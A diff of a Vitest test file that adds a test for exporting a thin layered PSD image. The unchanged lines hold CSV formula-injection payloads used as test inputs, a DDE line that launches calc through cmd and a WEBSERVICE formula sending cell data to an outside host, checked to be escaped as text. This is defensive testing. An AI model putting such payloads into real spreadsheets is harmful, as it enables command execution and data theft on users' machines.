@@ -7,6 +7,7 @@ import jpeg from 'jpeg-js';
 import { PNG } from 'pngjs';
 import { afterAll, expect, it } from 'vitest';
 
+import { joinPsd, splitPsd, withWholePicture } from '@/lib/automation/programBox/kit/container';
 import { extractImageDensityFromBytes } from '@/lib/image/density';
 
 import { takeForPerson, withoutFormulas } from './forPerson';
@@ -68,4 +69,10 @@ it('makes words of cells that a spreadsheet would run, and leaves numbers, price
   expect(withoutFormulas('=1+1,mug;@SUM(1)\t-2+3+cmd|\' /c calc\'!A0\n"=A1,""x""",+A1\n" =B1","\t=C1",\uff1dD1,- Cup')).toEqual({ text: '\'=1+1,mug;\'@SUM(1)\t\'-2+3+cmd|\' /c calc\'!A0\n"\'=A1,""x""",\'+A1\n"\' =B1","\'\t=C1",\'\uff1dD1,\'- Cup', cells: 9 });
   expect((await taken('list.csv', '\uFEFFT\u00fcr;=WEBSERVICE("http://x/"&A1)\n')).toString()).toBe('\uFEFFT\u00fcr;\'=WEBSERVICE("http://x/"&A1)\n');
   expect((await taken('note.txt', '=1+1')).toString()).toBe('=1+1');
+});
+
+it('hands over a layered file that is one pixel wide with all of its finished picture', async () => {
+  const width = 1, height = 3, data = Uint8ClampedArray.from([200, 30, 90, 255, 10, 220, 90, 255, 10, 30, 240, 255]), made = await taken('thin.psd', joinPsd(withWholePicture(splitPsd(writePsdUint8Array({ width, height, imageData: { width, height, data } }, { noBackground: true })), data))) as Buffer;
+  initializeCanvas(() => { throw new Error('There is no canvas here.'); }, (wide, high) => ({ width: wide, height: high, data: new Uint8ClampedArray(wide * high * 4), colorSpace: 'srgb' }) as ImageData);
+  expect([...readPsd(made, { useImageData: true }).imageData!.data]).toEqual([...data]);
 });
